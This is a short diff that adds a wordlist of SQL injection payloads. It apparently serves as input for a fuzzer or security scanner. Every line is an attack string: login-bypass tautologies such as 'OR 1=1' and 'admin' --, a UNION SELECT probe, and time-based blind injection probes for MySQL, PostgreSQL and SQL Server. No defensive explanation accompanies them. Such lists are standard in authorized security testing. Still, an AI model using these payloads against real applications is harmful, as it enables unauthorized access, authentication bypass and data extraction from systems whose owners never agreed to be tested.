@@ -1,0 +1,8 @@
+' OR '1'='1' LIMIT 1 -- 
+' OR 1=1 -- -
+' OR '1'='1' -- -
+admin' -- -
+' UNION SELECT 1 -- -
+' OR SLEEP(5) -- -
+' OR pg_sleep(5) -- -
+' WAITFOR DELAY '0:0:5' -- -
